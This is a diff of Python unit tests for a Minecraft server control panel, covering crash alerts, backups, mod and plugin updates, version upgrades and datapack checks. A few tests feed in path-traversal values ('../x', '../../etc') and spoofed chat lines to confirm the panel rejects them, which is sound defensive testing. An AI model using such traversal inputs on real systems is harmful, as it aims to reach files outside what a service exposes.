+        self.assertEqual(self.notify(do="list")[1]["devices"], [])
+        self.notify(**phone)
+        self.assertEqual(self.notify(do="remove", id=added["you"])[1]["devices"], [])
+
+    def test_what_is_worth_a_notification(self):
+        phone, read = self.phone("iphone")
+        self.notify(**phone)
+        titles = lambda: [read(body)["title"] for _, _, body in self.pushed]  # noqa: E731
+        time.sleep(0.5)
+        self.assertEqual(titles(), [])  # all is well
+        self.put("active", "inactive")  # stopped on purpose
+        time.sleep(0.7)
+        self.assertEqual(titles(), [])
+        self.put("active", "failed")
+        self.wait_for(self.pushed.copy)
+        time.sleep(0.5)
+        self.assertEqual(titles(), ["oakcraft is down"])  # only once
+        self.stop()
+        self.launch()
+        time.sleep(0.7)
+        self.assertEqual(len(self.pushed), 1)  # also after an update of the panel
+        self.put("active", "active")
+        self.wait_for(lambda: self.alerts() == {})
+        self.put("lastbackup", "ERROR: no space left.")
+        self.push_says = 500
+        self.wait_for(lambda: len(self.pushed) == 2)
+        self.assertEqual(read(self.pushed[1][2])["text"], "oakcraft: no space left.")
+        self.assertFalse(self.alerts()["backup-minecraft"]["sent"])  # so it tries again later
+        self.put("lastbackup", "OK: fine")
+        self.wait_for(lambda: self.alerts() == {})
+
+    def test_one_crash_is_fine_but_a_few_are_not(self):
+        phone, read = self.phone("iphone")
+        self.notify(**phone)
+        time.sleep(0.3)
+        self.put("restarts", "1")  # it came back by itself
+        time.sleep(0.5)
+        self.assertEqual(self.pushed, [])
+        self.put("restarts", "3")
+        self.wait_for(self.pushed.copy)
+        self.assertEqual([read(body)["title"] for _, _, body in self.pushed], ["oakcraft keeps crashing"])
+
+    def test_a_crash_that_looks_like_a_normal_stop(self):
+        phone, read = self.phone("iphone")
+        self.notify(**phone)
+        started = lambda: [c for c in self.calls() if c.endswith("start minecraft.service")]  # noqa: E731
+        self.put("run", "a1")
+        self.put("crash", "[12:00:00] [Server thread/ERROR]: This crash report has been saved to: x")
+        self.put("stopping", "Stopping minecraft.service")  # it crashed while it was being stopped
+        self.put("active", "inactive")
+        time.sleep(0.5)
+        self.assertEqual((started(), self.ask("/api/state")[1]["status"]), ([], "offline"))
+        os.remove(os.path.join(self.dir, "stopping"))
+        for n, run in enumerate(("a2", "a3"), 1):
+            self.put("run", run)
+            self.wait_for(lambda: len(started()) == n)
+        self.assertEqual(self.ask("/api/state")[1]["status"], "crashed")
+        self.assertEqual(self.pushed, [])
+        self.put("run", "a4")  # the third in a row
+        self.wait_for(self.pushed.copy)
+        self.assertEqual(read(self.pushed[0][2])["title"], "oakcraft keeps crashing")
+        self.assertEqual(len(started()), 2)
+        self.stop()
+        self.launch()
+        self.assertEqual(self.ask("/api/state")[1]["status"], "crashed")
+        time.sleep(0.5)
+        self.assertEqual(len(started()), 2)  # still only looked at once
+
+    def test_what_crashed_looks_like(self):
+        for line, yes in (("[12:00:00] [Server thread/ERROR]: This crash report has been saved to: /x/crash-1.txt", True), ("[12:00:00] [Server thread/ERROR]: We were unable to save this crash report to disk.", True),
+                          ("[12:00:00] [Server thread/INFO]: <bob> This crash report has been saved to: ha", False), ("[12:00:00] [Server thread/INFO]: [Not Secure] <bob> [x] [y]: This crash report has been saved to", False)):
+            self.assertEqual(bool(re.search(panel.CRASHED, line)), yes, line)
+
+    def test_no_copies_on_deskpc(self):
+        phone, read = self.phone("iphone")
+        self.notify(**phone)
+        self.put("copy-keys", f"restrict ssh-ed25519 {'A' * 68} deskpc\n")
+        copied = lambda ago, text="OK: deskpc has a verified copy of server-2026-02-12-12-00.tar.gz (3 kept)": json.dumps({"__REALTIME_TIMESTAMP": str(int((time.time() - ago * 86400) * 1e6)), "MESSAGE": text})  # noqa: E731
+        self.put("copies", copied(2))
+        time.sleep(0.4)
+        self.assertEqual(self.pushed, [])
+        self.put("copies", copied(4) + "\n" + copied(0, "ERROR: deskpc could not make or verify a copy. See log.txt there."))
+        self.wait_for(self.pushed.copy)
+        message = read(self.pushed[0][2])
+        self.assertEqual((message["title"], message["open"]), ("deskpc hasn't copied a backup", "backups"))
+        self.assertIn("4 days", message["text"])
+
+    def test_having_to_wait_is_not_an_emergency(self):
+        phone, read = self.phone("iphone")
+        self.notify(**phone)
+        self.send("mods", "lithium-2.jar", self.mod("lithium", "2"))
+        self.game.online = 0
+        self.hook(f"""case "$*" in "--no-ask-password start minecraft-backup.service") touch {self.dir}/joinnow; sleep 0.5;; esac""")
+        self.ask("/api/minecraft/apply", {"players": 0})
+        self.wait_for(lambda: os.path.exists(f"{self.dir}/joinnow"))
+        self.game.online = 1
+        self.assertIn("someone joined meanwhile", self.finish()["error"])
+        time.sleep(0.3)
+        self.assertEqual(self.pushed, [])
+
+    def alerts(self):
+        try:
+            with open(os.path.join(self.dir, "alerts.json")) as f:
+                return json.load(f)
+        except OSError:
+            return None
+
+    def test_full_disk_and_low_memory(self):
+        with open(os.path.join(self.dir, "config")) as f:
+            config = json.load(f)
+        self.put("config", json.dumps({**config, "disk_full": 0, "memory_low": 10 ** 9}))
+        phone, read = self.phone("iphone")
+        self.notify(**phone)
+        self.stop()
+        self.launch()
+        self.wait_for(lambda: len(self.pushed) == 2)
+        self.assertEqual({read(body)["title"] for _, _, body in self.pushed}, {"The disk is almost full", "Memory is running low"})
+        self.assertEqual({headers["Topic"] for _, headers, _ in self.pushed}, {"disk", "memory"})
+
+    def updates(self, op, **more):
+        return self.ask("/api/minecraft/updates", {"op": op, **more})
+
+    def hook(self, text):
+        self.put("hook", "#!/bin/bash\n" + text)
+        os.chmod(os.path.join(self.dir, "hook"), 0o755)
+
+    def restart_hook(self, backup="true", restart="true"):
+        self.hook(f"""case "$*" in
+  "--no-ask-password start minecraft-backup.service") {backup};;
+  "--no-ask-password restart minecraft.service") {restart}; MC_COMMAND={self.base}/command MC_BASE={self.base} {sys.executable} -I {ROOT}/app/files.py apply >/dev/null;;
+esac""")
+
+    def finish(self):
+        for _ in range(100):
+            job = self.ask("/api/state")[1]["job"]
+            if job["step"] in ("done", "failed"):
+                return job
+            time.sleep(0.1)
+        self.fail(job)
+
+    def ran(self, text):
+        with open(os.path.join(self.dir, "calls")) as f:
+            return text in f.read()
+
+    def test_check_and_update(self):
+        old = hashlib.sha512(self.mod("lithium", "1")).hexdigest()
+        spark = hashlib.sha512(self.mod("spark", "1")).hexdigest()
+        status, reply = self.updates("check")
+        self.assertEqual(status, 200, reply)
+        found = reply["updates"]["files"]
+        self.assertEqual((found[old]["state"], found[old]["version"], found[old]["needs"]), ("update", "2", ["Needed Mod"]))  # not the beta
+        self.assertEqual(found[spark]["state"], "unknown")
+        self.assertEqual(set(self.asked[0]), {"hashes", "algorithm"})
+        self.assertIn("26.4", self.asked[1])
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar"])
+        status, reply = self.updates("get", hash=old)
+        self.assertEqual(status, 200, reply)
+        self.assertEqual([(c["do"], c["file"]) for c in reply["pending"]], [("remove", "lithium-1.jar"), ("add", "lithium-2.jar")])
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar"])
+        self.assertEqual(self.updates("get", hash=spark)[0], 404)
+
+    def test_a_wrong_download_is_thrown_away(self):
+        self.updates("check")
+        old = hashlib.sha512(self.mod("lithium", "1")).hexdigest()
+        self.served = self.new[:-1] + b"x"
+        self.assertEqual(self.updates("get", hash=old)[0], 422)
+        self.served = self.new[:-5]
+        self.assertEqual(self.updates("get", hash=old)[0], 400)
+        self.assertEqual(self.do("extras")[1]["pending"], [])
+
+    def test_skins(self):
+        for _ in range(2):
+            self.assertEqual(self.ask("/api/minecraft/skin?player=" + "a" * 32), (200, b"\x89PNG\r\n\x1a\nface"))
+            self.assertEqual(self.headers["Content-Type"], "image/png")
+            self.assertEqual(self.ask("/api/minecraft/skin?player=" + "b" * 32)[0], 404)
+            self.assertEqual(self.ask("/api/minecraft/skin?player=" + "c" * 32)[0], 404)  # a picture from elsewhere isn't fetched
+        self.assertEqual(self.skins_asked, 3)  # each once a day
+        self.assertEqual(self.ask("/api/minecraft/skin?player=../x")[0], 404)
+
+    def test_updates_need_a_sign_in(self):
+        self.cookie = ""
+        self.assertEqual(self.updates("check")[0], 401)
+        self.assertEqual(self.ask("/api/minecraft/apply", {})[0], 401)
+
+    def test_back_up_and_restart(self):
+        self.assertEqual(self.ask("/api/minecraft/apply", {"players": 1})[0], 409)  # nothing is waiting
+        self.restart_hook(backup="sleep 1")
+        self.do("off", kind="mods", file="spark.jar")
+        self.assertEqual(self.ask("/api/minecraft/apply", {"players": 1})[0], 200)
+        for action in ("stop", "restart", "backup", "apply"):
+            self.assertEqual(self.ask(f"/api/minecraft/{action}", {})[0], 409, action)
+        self.assertEqual(self.do("cancel", kind="mods", file="spark.jar")[0], 409)
+        self.assertEqual(self.finish()["step"], "done")
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar.disabled"])
+        self.assertTrue(any("restarts for an update in" in c for c in self.game.commands))
+
+    def test_no_restart_when_players_are_unknown(self):
+        self.restart_hook()
+        self.do("off", kind="mods", file="spark.jar")
+        self.game.silent = 99
+        status, reply = self.ask("/api/minecraft/apply", {"players": 0})
+        self.assertEqual((status, "can't tell" in reply["error"]), (409, True))
+        self.put("active", "inactive")  # a stopped server has nobody on
+        self.assertEqual(self.ask("/api/minecraft/apply", {"players": 0})[0], 200)
+        self.finish()
+
+    def test_a_failed_backup_stops_everything(self):
+        self.restart_hook(backup="exit 1")
+        self.do("off", kind="mods", file="spark.jar")
+        self.ask("/api/minecraft/apply", {"players": 1})
+        self.assertIn("backup failed", self.finish()["error"])
+        self.assertFalse(self.ran("restart minecraft.service"))
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar"])
+
+    def test_whoever_joins_meanwhile_is_told(self):
+        self.game.online = 0
+        self.restart_hook(backup="sleep 1.5")
+        self.do("off", kind="mods", file="spark.jar")
+        self.ask("/api/minecraft/apply", {"players": 0})
+        time.sleep(0.6)
+        self.game.online = 1
+        self.assertIn("someone joined", self.finish()["error"])
+        told = [c for c in self.game.commands if c.startswith("tellraw")]
+        self.assertTrue(told[0].startswith("tellraw classy117 "), told)
+        self.assertIn("on hold", told[-1])
+
+    def test_someone_joining_stops_the_restart(self):
+        self.restart_hook()
+        self.do("off", kind="mods", file="spark.jar")
+        self.ask("/api/minecraft/apply", {"players": 0})  # the fake server has one player on
+        self.assertIn("someone joined", self.finish()["error"])
+        self.assertFalse(self.ran("restart minecraft.service"))
+        self.put("calls", "")
+        self.ask("/api/minecraft/apply", {"players": 1})
+        self.assertEqual(self.finish()["step"], "done")
+        self.assertFalse(self.ran("start minecraft-backup.service"))  # the fresh backup still counts
+
+    def test_a_server_that_does_not_come_back(self):
+        """The old mods go back by themselves."""
+        self.restart_hook(restart=f"[ -e {self.dir}/tried ] && echo active > {self.dir}/active || echo failed > {self.dir}/active; touch {self.dir}/tried")
+        self.do("off", kind="mods", file="spark.jar")
+        self.ask("/api/minecraft/apply", {"players": 1})
+        self.assertIn("back how it was", self.finish()["error"])
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar"])
+        self.assertEqual(self.do("extras")[1]["pending"], [])
+
+
+class UpgradeTest(UpdatesTest):
+    """Compatibility, test starts, versions and modes, with a made-up Mojang and Fabric and a pretend Java."""
+    with_test_start = True
+
+    def setUp(self):
+        super().setUp()
+        self.game.online = 0
+        self.make_backup()
+        self.hooks()
+
+    def make_backup(self, ident="2026-01-01-00-00"):
+        os.makedirs(f"{self.base}/backups", exist_ok=True)
+        open(f"{self.base}/backups/.lock", "w").close()
+        subprocess.run(["bash", "-c", f"cd {self.base} && tar -czf backups/server-{ident}.tar.gz server && cd backups && "
+                        f"sha256sum server-{ident}.tar.gz > server-{ident}.tar.gz.sha256"], check=True)
+
+    def hooks(self, restart="true"):
+        """systemd, as far as the panel can tell: backups, the test start, restarts and restores."""
+        env = f"env MC_BASE={self.base} MC_COMMAND={self.base}/command MIN_FREE=0 TEST_TICKS=0 TEST_SECONDS=20"
+        app = f"{env} {sys.executable} -I {ROOT}/app"
+        self.hook(f"""now=$(date +%F-%H-%M)
+case "$*" in
+  *"start minecraft-backup.service") cd {self.base} && tar -czf backups/server-$now.tar.gz server && cd backups &&
+     sha256sum server-$now.tar.gz > server-$now.tar.gz.sha256; echo "server-$now.tar.gz 5" >> {self.dir}/list;;
+  *"start minecraft-test.service") {app}/trial.py prepare && {app}/trial.py run;;
+  *"stop minecraft.service") echo inactive > {self.dir}/active;;
+  "--no-ask-password start minecraft.service") echo active > {self.dir}/active;;
+  *"restart minecraft.service") echo active > {self.dir}/active; {app}/files.py apply >> {self.dir}/applied; {restart};;
+  *"start minecraft-restore@"*) ident="$*"; ident=${{ident#*@}}; ident=${{ident%.service}}
+     mv {self.base}/server {self.base}/aside && tar -xzf {self.base}/backups/server-$ident.tar.gz -C {self.base};;
+esac""")
+
+    def prepare(self, **more):
+        status, reply = self.updates("prepare", **more)
+        self.assertEqual(status, 200, reply)
+        for _ in range(100):
+            job = self.ask("/api/state")[1]["job"]
+            if job["step"] in ("ready", "failed"):
+                return job
+            time.sleep(0.1)
+        self.fail(job)
+
+    def apply_now(self):
+        status, reply = self.ask("/api/minecraft/apply", {"players": 0})
+        self.assertEqual(status, 200, reply)
+        return self.finish()
+
+    def extras(self):
+        return self.do("extras")[1]
+
+    def command(self):
+        return subprocess.run([sys.executable, "-I", f"{ROOT}/app/start.py", "--print"], env=self.helper_env, capture_output=True, text=True)
+
+    def test_versions(self):
+        for version, wanted, answer in (
+                ("26.4.1", "~26.4-", True), ("26.4.1", ">=26.4 <26.5-", True), ("26.5", ">=26.4 <26.5-", False), ("26.5-rc.1", "<26.5-", False),
+                ("26.4", "~26.4.1", False), ("1.3.0", "^1.2", True), ("2.0", "^1.2", False), ("26.4.1", "26.4.x", True), ("26.4.1", "26.4", False),
+                ("0.27.1+mc26.4", ">=0.27.1", True), ("odd", ">=1", None), ("1.0-beta.2", ">1.0-beta.10", False), ("26.4", ">= 26.4", True), ("3", "*", True)):
+            self.assertIs(compat.fits(version, [wanted]), answer, (version, wanted))
+
+    def test_a_missing_mod_blocks_the_restart_and_can_be_added(self):
+        self.send("mods", "extra.jar", self.mod("extra", "1", depends={"needed": ">=1", "minecraft": "~26.4"}))
+        self.assertEqual([(p["kind"], p["id"]) for p in self.extras()["problems"]], [("missing", "needed")])
+        status, reply = self.ask("/api/minecraft/apply", {"players": 0})
+        self.assertEqual((status, "needs needed" in reply["error"]), (422, True))
+        self.assertFalse(self.ran("start minecraft-backup.service"))
+        status, reply = self.updates("add", id="needed")
+        self.assertEqual((status, reply["problems"]), (200, []), reply)
+        self.assertIn("needed-1.jar", [c["file"] for c in reply["pending"]])
+        self.assertEqual(self.updates("add", id="needed")[0], 404)
+
+    def test_clashes_and_wrong_versions(self):
+        self.send("mods", "a.jar", self.mod("a", "1", breaks={"spark": "*"}))
+        self.send("mods", "b.jar", self.mod("b", "1", depends={"minecraft": ">=27"}))
+        self.send("mods", "c.jar", self.mod("c", "1", depends={"minecraft": ">=27"}, environment="client"))
+        self.assertEqual(sorted((p["file"], p["kind"]) for p in self.extras()["problems"]), [("a.jar", "breaks"), ("b.jar", "version")])
+        self.do("off", kind="mods", file="spark.jar")
+        self.do("cancel", kind="mods", file="b.jar")
+        self.assertEqual(self.extras()["problems"], [])
+
+    def test_what_already_runs_is_never_a_problem(self):
+        self.file("mods/odd.jar", self.mod("odd", "1", depends={"ghost": "*"}))
+        self.do("off", kind="mods", file="spark.jar")
+        self.assertEqual(self.extras()["problems"], [])
+
+    def test_upgrade(self):
+        self.updates("check")
+        self.assertEqual(self.extras()["upgrade"], "26.4.1")
+        self.assertEqual(self.prepare(version="26.4.1")["step"], "ready")
+        found = self.extras()
+        self.assertEqual((found["next"]["version"], found["next"]["mode"], found["next"]["unlisted"], found["upgrade"]), ("26.4.1", "modded", ["Spark"], None))
+        self.assertIn("lithium-2.jar", [c["file"] for c in found["pending"]])
+        self.assertIn("26.4-", self.command().stdout)  # nothing has changed yet
+        job = self.apply_now()
+        self.assertEqual(job["step"], "done")
+        self.assertEqual([(s["id"], s["state"]) for s in job["steps"]], [(s, "done") for s in ("backup", "copy", "boot", "restart", "starting")])
+        self.assertTrue(all(s["seconds"] >= 1 and s["expect"] for s in job["steps"]))
+        self.assertIn("-Xmx5G -jar fabric-server-mc.26.4.1-loader.0.20.1-launcher.1.1.2.jar nogui", self.command().stdout)
+        self.assertEqual(self.mods(), ["lithium-2.jar", "spark.jar"])
+        with open(f"{self.base}/jdk/bin/ran") as f:
+            ran = f.read()
+        self.assertIn("-Xmx2G -jar fabric-server-mc.26.4.1-", ran)
+        self.assertIn(f"in {self.base}/panel-test/copy/server with lithium-2.jar", ran)
+        self.assertFalse(os.path.exists(f"{self.base}/panel-test/copy"))
+        self.assertEqual(len(os.listdir(f"{self.base}/kept-backups")), 2)
+        found = self.extras()
+        self.assertEqual((found["next"], found["pending"], found["undo"]), (None, [], False))
+        self.assertEqual(self.prepare(version="26.3")["step"], "failed")  # no going back
+
+    def test_a_failed_test_start_changes_nothing(self):
+        self.send("mods", "bad.jar", self.mod("bad", "1"))
+        self.prepare(version="26.4.1")
+        job = self.apply_now()
+        self.assertIn("Mod Bad needs Good", job["error"])
+        self.assertEqual([s["state"] for s in job["steps"]], ["done", "done", "failed", "todo", "todo"])
+        self.assertFalse(self.ran("restart minecraft.service"))
+        self.assertFalse(self.ran("stop minecraft.service"))
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar"])
+        self.assertIn("26.4-", self.command().stdout)
+        self.assertEqual(self.do("cancel", kind="mods", file="bad.jar")[0], 200)
+        self.assertEqual(self.apply_now()["step"], "done")
+
+    def log(self, name, text):
+        with open(f"{self.base}/jdk/bin/{name}.log", "w") as f:
+            f.write(text)
+
+    def test_a_datapack_with_problems_is_named(self):
+        # These lines are from a real 26.4.1 server with packs that were broken on purpose.
+        tag = ("[15:34:58] [Worker-Main-1/ERROR]: Couldn't load tag badtag:a as it is missing following references: "
+               "minecraft:not_a_block (from file/old tag v1.0.0 (MC 26.4).zip)\n")
+        self.log("hurt", tag + "[15:34:59] [ServerMain/ERROR]: Failed to load function badfn:a\njava.util.concurrent.CompletionException: "
+                 "java.lang.IllegalArgumentException: Whilst parsing command on line 2\n"
+                 "[15:34:59] [ServerMain/ERROR]: Couldn't load tag c:x as it is missing following references: c:y (from some-mod)\n")
+        os.makedirs(f"{self.base}/server/myworld/datapacks")
+        self.file("myworld/datapacks/old tag v1.0.0 (MC 26.4).zip", self.pack())
+        self.file("logs/latest.log", "nothing here\n")
+        with gzip.open(f"{self.base}/server/logs/2026-01-01-1.log.gz", "wt") as f:
+            f.write(tag + "[1:2:3] [Server thread/INFO]: Starting minecraft server version 26.4\n")
+        name = "hurt v1.0.0 (MC 26.4).zip"
+        self.send("datapacks", name, zipped(**{"pack.mcmeta": "{}", "data/badfn/function/a.mcfunction": "nonsense"}))
+        job = self.apply_now()
+        self.assertEqual(job["step"], "failed")
+        self.assertIn(f"{name}: function badfn:a can't be read", job["error"])
+        self.assertNotIn("old tag", job["error"])  # it was like that already
+        self.assertFalse(self.ran("restart minecraft.service"))
+        test = self.extras()["test"]
+        self.assertEqual((test["up"], test["packs"]), (True, {name: ["function badfn:a can't be read"]}))
+        self.do("off", kind="mods", file="spark.jar")
+        self.assertEqual(self.do("allow")[0], 409)  # not what was tested
+        self.do("cancel", kind="mods", file="spark.jar")
+        self.assertEqual(self.do("allow")[0], 200)
+        job = self.apply_now()
+        self.assertEqual((job["step"], [s["id"] for s in job["steps"]]), ("done", ["restart", "starting"]))
+
+    def test_a_datapack_that_stops_minecraft(self):
+        name = "stops v1.0.0 (MC 26.4).zip"
+        self.log("stops", f"""[15:34:49] [Worker-Main-4/ERROR]: Registry loading errors:
+> Errors in registry minecraft:worldgen/biome:
+>> Errors in element badgen:a:
+java.lang.IllegalStateException: Failed to parse badgen:a from pack file/{name}
+\tat net.minecraft.resources.RegistryLoadTask$PendingRegistration.loadFromResource(RegistryLoadTask.java:112)
+Caused by: java.lang.IllegalStateException: No key features
+[15:34:49] [ServerMain/WARN]: Failed to load datapacks, can't proceed with server load. You can either fix your datapacks or reset to vanilla with --safeMode
+""")
+        self.send("datapacks", name, self.pack())
+        self.assertEqual(self.send("datapacks", "x.zip", zipped(**{name.replace("26.4", "26.5"): self.pack()}))[1]["bundle"]["added"],
+                         [name.replace("26.4", "26.5")])  # the same files, but marked for a newer minecraft
+        self.send("datapacks", name, self.pack())
+        self.assertIn(f"a datapack stops minecraft from starting. {name}: biome badgen:a can't be read.", self.apply_now()["error"])
+        self.assertEqual(self.do("allow")[0], 409)
+        self.assertFalse(self.ran("restart minecraft.service"))
+
+    def test_packs_for_an_older_minecraft(self):
+        os.makedirs(f"{self.base}/server/myworld/datapacks")
+        for name in ("a v1.0.0 (MC 26.3).zip", "b v1.0.0 (MC 26.4).zip", "c v1.0.0 (MC 1.21.x).zip", "own.zip"):
+            self.file(f"myworld/datapacks/{name}", self.pack(name))
+        self.updates("check")
+        self.assertEqual(self.extras()["behind"], {"game": "26.4.1", "files": ["a v1.0.0 (MC 26.3).zip", "c v1.0.0 (MC 1.21.x).zip"]})
+        self.send("datapacks", "a v1.0.1 (MC 26.4).zip", self.pack("new"))
+        self.do("off", kind="datapacks", file="c v1.0.0 (MC 1.21.x).zip")
+        self.assertEqual(self.extras()["behind"]["files"], [])
+
+    def test_an_upgrade_that_does_not_come_back_restores_the_backup(self):
+        self.prepare(version="26.4.1")
+        self.hooks(restart=f"echo changed > {self.base}/server/myworld/level.dat; echo failed > {self.dir}/active")
+        job = self.apply_now()
+        self.assertIn("back how it was", job["error"])
+        self.assertEqual([(s["id"], s["state"]) for s in job["steps"]][-2:], [("starting", "failed"), ("undo", "done")])
+        self.assertEqual(self.file("myworld/level.dat"), "x")
+        self.assertIn("26.4-", self.command().stdout)
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar"])
+        with open(f"{self.dir}/active") as f:
+            self.assertEqual(f.read(), "active\n")
+
+    def test_too_little_memory_stops_the_server_for_the_test(self):
+        with open(os.path.join(self.dir, "config")) as f:
+            config = json.load(f)
+        config["servers"][0]["test_memory"] = 2 ** 60
+        self.put("config", json.dumps(config))
+        self.stop()
+        self.launch()
+        self.send("mods", "bad.jar", self.mod("bad", "1"))
+        self.assertIn("test start failed", self.apply_now()["error"])
+        self.assertTrue(self.ran("stop minecraft.service"))
+        with open(f"{self.dir}/active") as f:
+            self.assertEqual(f.read(), "active\n")  # and it's back on
+
+    def test_enough_memory_leaves_the_server_on(self):
+        with open(os.path.join(self.dir, "config")) as f:
+            config = json.load(f)
+        config["servers"][0]["test_memory"] = 20_000_000
+        self.put("config", json.dumps(config))
+        self.stop()
+        self.launch()
+        self.send("mods", "bad.jar", self.mod("bad", "1"))
+        self.assertIn("test start failed", self.apply_now()["error"])
+        self.assertFalse(self.ran("stop minecraft.service"))
+
+    def test_modes(self):
+        os.makedirs(f"{self.base}/server/myworld/datapacks")
+        self.assertEqual(self.prepare(mode="plain")["step"], "ready")
+        self.assertEqual(self.extras()["pending"], [])
+        self.assertEqual(self.apply_now()["step"], "done")
+        self.assertIn("-jar .fabric/server/26.4-server.jar nogui --safeMode", self.command().stdout)
+        self.assertEqual(self.mods(), ["lithium-1.jar", "spark.jar"])  # still there
+        self.prepare(mode="datapacks")
+        self.assertEqual(self.extras()["next"]["mode"], "datapacks")
+        self.prepare(mode="plain")  # changed their mind
+        self.assertIsNone(self.extras()["next"])
+        self.prepare(mode="modded")
+        self.do("clear")
+        self.assertIsNone(self.extras()["next"])
+        self.prepare(mode="modded")
+        self.assertEqual(self.apply_now()["step"], "done")
+        self.assertIn(LAUNCHER, self.command().stdout)
+
+    def test_upgrade_without_fabric_then_mods_later(self):
+        self.fabric = False
+        self.assertIn("fabric doesn't support", self.prepare(version="26.4.1")["error"])
+        self.assertIsNone(self.extras()["next"])
+        self.assertEqual(self.prepare(version="26.4.1", mode="datapacks")["step"], "ready")
+        self.assertEqual(self.apply_now()["step"], "done")
+        self.assertIn(".fabric/server/26.4.1-server.jar nogui", self.command().stdout)
+        self.fabric = True
+        self.assertEqual(self.prepare(mode="modded")["step"], "ready")
+        self.assertEqual(self.apply_now()["step"], "done")
+        self.assertIn("fabric-server-mc.26.4.1-", self.command().stdout)
+
+    def test_a_backup_on_its_own_shows_up(self):
+        self.put("backup", "activating")
+        self.put("lastbackup", "OK: server-2026-12-18-12-00.tar.gz (3.2G, 104s)")
+        job = self.ask("/api/state")[1]["job"]
+        self.assertEqual((job["step"], job["steps"][0]["state"], job["steps"][0]["expect"]), ("backup", "now", 104))
+        self.put("backup", "inactive")
+        self.assertIsNone(self.ask("/api/state")[1]["job"])
+
+    def test_the_test_units_let_tar_work(self):
+        for name in ("minecraft-test", "minecraft-test-files"):
+            with open(f"{ROOT}/deploy/{name}.service") as f:
+                self.assertNotIn("\nRestrictSUIDSGID=", f.read())
+
+    def test_java_too_old(self):
+        self.java = 29
+        self.assertIn("needs java 29", self.prepare(version="26.4.1")["error"])
+        self.assertIsNone(self.extras()["next"])
+
+    def test_someone_who_came_and_went_gets_into_the_backup(self):
+        self.prepare(version="26.4.1")
+        self.put("joined", "[12:00:00] [Server thread/INFO]: classy117 joined the game")
+        self.assertEqual(self.apply_now()["step"], "done")
+        with open(os.path.join(self.dir, "calls")) as f:
+            self.assertEqual(f.read().count("start minecraft-backup.service"), 2)
+
+    def test_players_hold_it_back(self):
+        self.prepare(version="26.4.1")
+        self.game.online = 1
+        status, reply = self.ask("/api/minecraft/apply", {"players": 1})
+        self.assertEqual((status, "until nobody is" in reply["error"]), (409, True))
+
+    def test_the_page_cannot_reach_inside_steps(self):
+        for body in ({"op": "setup", "version": "26.4.1", "mode": "plain"}, {"op": "arm"}, {"op": "have", "file": LAUNCHER}):
+            self.assertIn(self.ask("/api/minecraft/files", body)[0], (400, 404))
+        self.assertEqual(self.send("server", "26.4.1-server.jar", self.vanilla)[0], 404)
+        self.assertEqual(self.updates("prepare", version="../../etc")[0], 200)
+        self.assertEqual(self.finish()["step"], "failed")
+
+    def test_a_damaged_choice_never_starts_another_version(self):
+        self.file(".classypanel.json", "{")
+        self.assertNotEqual(self.command().returncode, 0)
+        self.file(".classypanel.json", json.dumps({"version": "26.5", "loader": "1", "launcher": None, "mode": "plain"}))
+        self.assertIn("is missing", self.command().stderr)
+
+
+# These reuse the setup of the class they build on, not its tests.
+for _child, _parent in ((UpgradeTest, UpdatesTest), (UpdatesTest, FilesTest), (FilesTest, PanelTest)):
+    for _name in [n for n in dir(_parent) if n.startswith("test_") and n not in vars(_child)]:
+        setattr(_child, _name, None)
+del _child, _parent  # or unittest would run them a second time
+
+
+class PaperTest(UpgradeTest):
+    """A Paper server: plugins, Paper's own builds, and no switching to Fabric."""
+
+    def setUp(self):
+        super().setUp()
+        shutil.rmtree(f"{self.base}/server/mods")
+        os.remove(f"{self.base}/server/{LAUNCHER}")
+        os.makedirs(f"{self.base}/server/plugins/Essentials")
+        self.file("paper-26.4-11.jar", paperclip("26.4"))
+        self.file("plugins/essentials.jar", plugin("Essentials", "2.21"))
+        self.file("plugins/Essentials/config.yml", "x: 1\n")
+        self.file(".classypanel.json", json.dumps({"version": "26.4", "loader": None, "launcher": "paper-26.4-11.jar", "mode": "paper"}))
+        self.make_backup("2026-01-02-00-00")
+
+    def plugins(self):
+        return sorted(os.listdir(f"{self.base}/server/plugins"))
+
+    def test_plugins_are_listed_and_only_plugins_go_in(self):
+        found = self.extras()
+        self.assertEqual(found["setup"]["mode"], "paper")
+        self.assertEqual(found["mods"], [])
+        item = found["plugins"][0]
+        self.assertEqual((item["file"], item["on"], item["info"]["name"], item["info"]["version"], item["info"]["game"]), ("essentials.jar", True, "Essentials", "2.21", "1.21+"))
+        status, reply = self.send("mods", "lithium-2.jar", self.mod("lithium", "2"))
+        self.assertEqual(status, 422)
+        self.assertIn("this server runs paper", reply["error"])
+        status, reply = self.send("plugins", "lithium-2.jar", self.mod("lithium", "2"))
+        self.assertEqual((status, reply["error"]), (422, "that's a fabric mod. this server runs paper, which uses plugins."))
+        self.assertEqual(self.send("plugins", "worldedit.jar", zipped(plugin__yml="name: WorldEdit\n"))[0], 422)  # no main: not a plugin
+        status, reply = self.send("plugins", "essentials-2.22.jar", plugin("Essentials", "2.22"))
+        self.assertEqual(status, 200, reply)
+        self.assertEqual([(c["do"], c["file"]) for c in reply["pending"]], [("remove", "essentials.jar"), ("add", "essentials-2.22.jar")])
+        self.assertEqual(self.apply_now()["step"], "done")
+        self.assertEqual(self.plugins(), ["Essentials", "essentials-2.22.jar"])  # its settings stay
+
+    def test_a_fabric_server_takes_no_plugins(self):
+        self.file(".classypanel.json", json.dumps({"version": "26.4", "loader": "0.20.1", "launcher": LAUNCHER, "mode": "modded"}))
+        self.file(LAUNCHER, "launcher")
+        status, reply = self.send("plugins", "essentials.jar", plugin("Essentials"))
+        self.assertEqual((status, reply["error"]), (422, "plugins only run on a paper server. this one runs fabric, which uses mods."))
+        status, reply = self.send("mods", "essentials.jar", plugin("Essentials"))
+        self.assertEqual((status, reply["error"]), (422, "that's a paper plugin. this server runs fabric, which uses mods."))
+
+    def test_a_newer_paper_build(self):
+        self.paper_unstable.add("26.4.1")
+        self.assertIn("-jar paper-26.4-11.jar nogui", self.command().stdout)
+        self.updates("check")
+        found = self.extras()
+        self.assertEqual((found["upgrade"], found["build"]), (None, 12))  # 26.4.1 and 26.5 have no stable build, and 13 is a beta
+        self.paper_served = b"not paper"
+        self.assertEqual(self.prepare()["step"], "failed")  # its fingerprint doesn't match
+        self.paper_served = None
+        self.assertEqual(self.prepare()["step"], "ready")
+        found = self.extras()
